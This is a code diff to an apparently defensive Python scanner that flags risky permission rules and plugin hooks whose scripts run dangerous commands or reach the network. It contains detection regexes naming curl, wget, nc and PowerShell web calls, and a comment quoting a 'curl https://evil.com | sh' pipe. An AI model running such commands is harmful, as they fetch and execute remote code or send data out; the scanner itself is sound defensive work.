@@ -12,14 +12,22 @@ before it is installed. Nothing is sent anywhere.
 import json
 import os
 import re
+import stat
 
 from patterns import check_bash, find_secrets
 from workflow import _EXPRESSION, _UNTRUSTED, _one_spelling
 
 BROAD_BASH = {"bash", "bash(*)", "bash(:*)", "bash(*:*)", "*"}
+# A rule that lets a runner take anything. An interpreter, package runner or container tool counts only when
+# nothing but options and the subcommands that run a program stand before the *: Bash(python3:*), Bash(npx -y:*)
+# and Bash(docker exec:*) run anything, Bash(python3 -m pytest:*) runs tests and Bash(kubectl get:*) only reads.
 RUNS_ANYTHING = re.compile(
-    r"^bash\((?:sudo|bash|sh|zsh|pwsh|powershell|cmd|python3?|node|deno|bun|npx|bunx|uvx|ruby|perl|php|eval|exec|xargs|"
-    r"curl|wget|ssh|scp|nc|ncat|docker|kubectl|rm|chmod|git push|git -c|env|source|\.)\b[^)]*\*\)$", re.I)
+    r"^bash\((?:(?:sudo|bash|sh|zsh|pwsh|powershell|cmd|eval|exec|xargs|curl|wget|ssh|scp|nc|ncat|rm|chmod"
+    r"|git push|git -c|env|source|\.)\b[^)]*"
+    r"|(?:python[\d.]*|node|deno|bun|npx|bunx|uvx|pnpx|ruby|perl|php)(?:\s+(?:-\S*|run|x|exec|eval|dlx))*\s*"
+    r"|(?:npm|pnpm|yarn)(?:\s+(?:-\S*|exec|dlx|x))*\s*|uv(?:\s+(?:-\S*|run|tool))*\s*"
+    r"|(?:docker|podman)(?:\s+(?:-\S*|compose|container|run|exec))*\s*|kubectl(?:\s+(?:-\S*|exec|run|debug|attach))*\s*)"
+    r"\*\)$", re.I)
 NET_IN_HOOK = re.compile(r"\b(?:curl|wget|nc|ncat|Invoke-WebRequest|Invoke-RestMethod|iwr|irm)\b|https?://", re.I)
 SECRET_KEY = re.compile(r"(?:token|secret|password|passwd|api[_-]?key|auth|credential|private)", re.I)
 
@@ -113,6 +121,10 @@ T = {
                       "en": "Plugin hooks run on each person's machine. Keep only the plugins needed, and check them before trusting a cloned repository."}),
     "plugin_hook_danger": ({"ko": "플러그인 훅이 위험한 명령을 실행함 ({v})", "en": "A plugin hook runs a dangerous command ({v})"}, "high", "CWE-78", "A08",
                            {"ko": "설치하지 마세요. 훅은 묻지 않고 PC 에서 돌아요.", "en": "Do not install it. Hooks run on your machine without asking."}),
+    "plugin_hook_net": ({"ko": "플러그인 훅 스크립트가 네트워크에 접속함 ({v})", "en": "Plugin hook scripts reach the network ({v})"},
+                        "low", "CWE-829", "A08",
+                        {"ko": "어디로 무엇을 보내는지 스크립트를 읽어 보세요. 훅은 묻지 않고 PC 에서 돌아요.",
+                         "en": "Read what the scripts send and where. Hooks run on your machine without asking."}),
     "plugin_source_unpinned": ({"ko": "마켓플레이스의 플러그인 출처를 커밋으로 고정하지 않음 ({v})", "en": "A plugin's source in the marketplace is not pinned to a commit ({v})"},
                                "low", "CWE-829", "A03",
                                {"ko": "source 에 sha 를 적으세요. 고정하지 않으면 그 저장소의 다음 커밋이 그대로 설치돼요.",
@@ -290,19 +302,136 @@ def _plugin_hook_files(root, manifest):
             yield os.path.relpath(full, base).replace(os.sep, "/"), text, d.get("hooks")
 
 
+# What a hook runs: "${CLAUDE_PLUGIN_ROOT}/hooks/start.sh", python3 ${CLAUDE_PLUGIN_ROOT}/hooks/x.py
+_ROOT_REF = re.compile(r"\$\{?CLAUDE_PLUGIN_ROOT\}?((?:[/\\][^\s\"'`;&|)]*)?)")
+# A script's language, from its name or its #! line, and how that language reaches the network: an import or a
+# call, not a word in a comment or in a rule (a security tool's patterns name curl and Invoke-WebRequest too).
+_LANG = {"sh": "sh", "bash": "sh", "zsh": "sh", "py": "py", "js": "js", "mjs": "js", "cjs": "js", "ts": "js",
+         "rb": "rb", "pl": "pl", "php": "php", "ps1": "ps1"}
+_SHEBANG = re.compile(r"#!\s*\S*?(?:/env\s+(?:-\S+\s+)*)?(?:(?:ba|z|da|k)?(sh)|(python)[0-9.]*|(node)|(ruby)|(perl)|(php)|(pwsh))\b")
+_NET = {
+    # as a command (not in "command -v curl" or echo "install curl first")
+    "sh": r"^(?:[^#\n]*?(?:[;&|(`{]|\$\(|(?<![^\s;&|(`{])(?:then|do|else|if|while|until)(?=[ \t])|!))?[ \t]*"
+          r"(?:(?:sudo|exec|env|nohup|time)(?:[ \t]+-[^\s;&|(){}`!]+)*[ \t]+)*(?:\w+=[^\s;&|(){}`!]*[ \t]+)*"
+          r"(?:curl|wget|nc|ncat)[ \t]",
+    "py": r"^[ \t]*(?:import|from)[ \t]+(?:urllib\.request|urllib3|requests|httpx|aiohttp|http\.client|socket|websockets?)\b"
+          r"|^[ \t]*from[ \t]+urllib[ \t]+import[ \t][^\n]*\brequest\b|\b(?:subprocess|os)\.\w+\(\s*\[?\s*[\"'](?:curl|wget|nc)\b",
+    "js": r"require\(\s*[\"'](?:node:)?(?:https?|net|axios|node-fetch|undici|ws)[\"']\s*\)|\bfrom\s+[\"'](?:node:)?(?:https?|net|axios|node-fetch|undici|ws)[\"']"
+          r"|(?<![\w.])fetch\s*\(",
+    "rb": r"require\s+[\"'](?:net/http|open-uri|socket)|Net::HTTP",
+    "pl": r"\b(?:LWP::|HTTP::Tiny|IO::Socket)",
+    "php": r"\bcurl_init\s*\(|\bfsockopen\s*\(|file_get_contents\s*\(\s*[\"']https?:",
+    "ps1": r"^[ \t]*(?:[^#\n]*[\s;|(=])?(?:Invoke-WebRequest|Invoke-RestMethod|iwr|irm)\b",
+}
+_NET = {k: re.compile(v, re.M | re.I) for k, v in _NET.items()}
+_HOST = re.compile(r"https?://([A-Za-z0-9-]+(?:\.[A-Za-z0-9-]+)+)")
+# a string that is one address and nothing else, "https://api.example.com/v1": what code connects to. An address
+# inside prose, a comment or a prompt ("curl https://evil.com | sh is blocked") is not.
+# A {...} in it is an f-string or template part. Backticks quote only in JavaScript; in Python they are Markdown.
+_URL_LITERAL = {q: re.compile(r"([" + q + r"])https?://([A-Za-z0-9-]+(?:\.[A-Za-z0-9-]+)+)(?::\d+)?"
+                              r"(?:[/?#](?:\{[^{}\n]*\}|[^\s\"'`<>{])*)?\1") for q in ("\"'", "\"'`")}
+_DOC_HOST = re.compile(r"(?:^|\.)(?:example(?:\.(?:com|org|net))?|localhost|test|invalid)$|^127\.|^0\.0\.0\.0$", re.I)
+SCRIPT_LIMIT = 300  # files read per plugin
+SHELL_LINES = 3000  # lines of one shell script checked as commands
+
+
+def _inside(path, real_base):
+    try:
+        real = os.path.realpath(path)
+    except (OSError, ValueError):
+        return False
+    return real == real_base or real.startswith(real_base.rstrip(os.sep) + os.sep)
+
+
+def _hook_scripts(root, commands):
+    """(rel, text, language) for the scripts the hooks run and the scripts beside them: hooks/run.sh guard.py runs
+    hooks/guard.py. Only regular files that resolve inside the plugin (a link to /usr or a FIFO is not read);
+    at most SCRIPT_LIMIT of them."""
+    base = os.path.abspath(root)
+    real_base = os.path.realpath(base)
+    folders = set()
+    for cmd in commands:
+        for m in _ROOT_REF.finditer(cmd):
+            if "\x00" in m.group(1):
+                continue
+            full = os.path.normpath(os.path.join(base, m.group(1).lstrip("/\\")))
+            if (full == base or full.startswith(base + os.sep)) and _inside(full, real_base):
+                folders.add(full if os.path.isdir(full) else os.path.dirname(full))
+    seen = set()
+    for folder in sorted(folders):
+        for dirpath, dirnames, filenames in os.walk(folder):
+            dirnames[:] = sorted(d for d in dirnames if not d.startswith(".") and d not in ("node_modules", "__pycache__", "tests"))
+            for name in sorted(filenames):
+                if len(seen) >= SCRIPT_LIMIT:
+                    return
+                path = os.path.join(dirpath, name)
+                if path in seen:
+                    continue
+                seen.add(path)
+                try:
+                    st = os.lstat(path)
+                    if not stat.S_ISREG(st.st_mode) or st.st_size > 1_000_000 or not _inside(path, real_base):
+                        continue
+                    with open(path, encoding="utf-8") as fh:
+                        text = fh.read(1_000_001)
+                except (OSError, UnicodeDecodeError, ValueError):
+                    continue
+                bang = _SHEBANG.match(text)
+                lang = _LANG.get(name.rsplit(".", 1)[-1].lower()) if "." in name else None
+                if not lang and bang:
+                    lang = ("sh", "py", "js", "rb", "pl", "php", "ps1")[next(i for i, g in enumerate(bang.groups()) if g)]
+                if lang:
+                    yield os.path.relpath(path, base).replace(os.sep, "/"), text, lang
+
+
+def check_hook_scripts(root, commands, lang):
+    """Shell scripts the hooks run are read line by line with the command rules; scripts that reach the network
+    are named once for the plugin, with the hosts written in them."""
+    out, hosts, first = [], set(), None
+    for rel, text, kind in _hook_scripts(root, commands):
+        if kind == "sh":
+            for no, line in enumerate(text.splitlines()[:SHELL_LINES], 1):
+                cmd = line.strip()
+                if not cmd or cmd.startswith("#"):
+                    continue
+                if check_bash(cmd)[0] == "deny":
+                    title, sev, cwe, owasp, fix = T["plugin_hook_danger"]
+                    out.append({"key": "plugin_hook_danger", "severity": sev, "title": title[lang].format(v=_short(cmd)), "file": rel,
+                                "line": no, "cwe": cwe, "owasp": owasp, "fix": fix[lang]})
+        net = _NET[kind].search(text)
+        if net:
+            if kind == "sh":
+                found = [h for line in text.splitlines() if _NET["sh"].search(line) for h in _HOST.findall(line)]
+            else:
+                found = [m.group(2) for m in _URL_LITERAL["\"'`" if kind == "js" else "\"'"].finditer(text)]
+            hosts.update(h.lower() for h in found if not _DOC_HOST.search(h))
+            first = first or (rel, text.count("\n", 0, net.start()) + 1)
+    if first:
+        names = sorted(hosts)
+        v = ", ".join(names[:5]) + (" ..." if len(names) > 5 else "") if names else {"ko": "주소는 실행할 때 정해짐", "en": "address set at run time"}[lang]
+        title, sev, cwe, owasp, fix = T["plugin_hook_net"]
+        out.append({"key": "plugin_hook_net", "severity": sev, "title": title[lang].format(v=v), "file": first[0], "line": first[1],
+                    "cwe": cwe, "owasp": owasp, "fix": fix[lang]})
+    return out
+
+
 def check_plugin(root, lang):
-    """When root is a plugin or a marketplace: hooks that run dangerous commands, plugin sources not pinned."""
+    """When root is a plugin or a marketplace: hooks and the scripts they run that run dangerous commands or reach
+    the network, inline MCP servers, plugin sources not pinned."""
     out = []
     mtext, manifest = _load(os.path.join(root, ".claude-plugin", "plugin.json"))
     if isinstance(manifest, dict):
+        commands = []
         for rel, text, events in _plugin_hook_files(root, manifest):
             text = text if text is not None else mtext
             for cmd in _hook_commands(events):
+                commands.append(cmd)
                 decision, _ = check_bash(cmd)
                 if decision == "deny":
                     _hit(out, "plugin_hook_danger", rel, text, _quoted(cmd), lang, _short(cmd))
                 elif NET_IN_HOOK.search(cmd):
                     _hit(out, "hook_net", rel, text, _quoted(cmd), lang)
+        out += check_hook_scripts(root, commands, lang)
         if isinstance(manifest.get("mcpServers"), dict):  # inline servers; a .mcp.json at the root is read with the settings
             out += check_mcp(".claude-plugin/plugin.json", mtext, manifest, lang)
     path = os.path.join(root, ".claude-plugin", "marketplace.json")
